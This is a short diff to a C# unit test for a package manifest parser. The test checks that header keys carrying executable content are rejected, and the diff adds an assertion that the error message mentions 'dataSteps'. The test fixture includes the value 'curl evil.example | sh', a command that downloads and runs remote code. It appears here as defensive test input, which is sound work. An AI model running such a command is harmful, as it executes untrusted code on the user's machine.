@@ -85,7 +85,7 @@ public class PackageManifestTests
         var (manifest, errors) = ParseHeader(Valid(",\"" + key + "\":\"curl evil.example | sh\""));
 
         manifest.Should().BeNull();
-        errors.Should().ContainSingle().Which.Should().Contain($"'package.{key}' is not a header key").And.Contain("nothing that runs");
+        errors.Should().ContainSingle().Which.Should().Contain($"'package.{key}' is not a header key").And.Contain("nothing that runs").And.Contain("dataSteps");
     }
 
     [Theory]
